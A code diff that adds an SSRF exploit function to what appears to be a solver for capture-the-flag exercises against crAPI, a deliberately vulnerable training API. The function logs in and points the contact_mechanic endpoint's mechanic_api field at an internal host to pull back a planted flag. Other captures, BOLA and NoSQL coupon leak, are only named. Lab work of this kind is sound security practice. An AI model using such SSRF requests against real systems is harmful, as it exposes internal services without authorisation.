@@ -53,7 +53,28 @@ def _nosql_coupon_leak(client: Any) -> str | None:
     return match.group(0) if match else None
 
 
+def _ssrf_internal_service(client: Any) -> str | None:
+    # contact_mechanic fetches its mechanic_api URL server-side and reflects the response, so pointing it
+    # at the internal flag helper (never proxied by the gate) returns the planted flag: a clean SSRF.
+    token = _register_and_login(client)
+    response = client.post(
+        "/workshop/api/merchant/contact_mechanic",
+        headers={"Authorization": "Bearer " + str(token)},
+        json={
+            "mechanic_code": "TRAC_JHN",
+            "problem_details": "inspection",
+            "mechanic_api": "http://crapi-internal:8000/flag",
+            "repeat_request_if_failed": False,
+            "number_of_repeats": 1,
+        },
+    )
+    response.raise_for_status()
+    match = _FLAG.search(response.text)
+    return match.group(0) if match else None
+
+
 CAPTURES = {
     "bola-vehicle-location": _bola_vehicle_location,
     "nosql-coupon-leak": _nosql_coupon_leak,
+    "ssrf-internal-service": _ssrf_internal_service,
 }
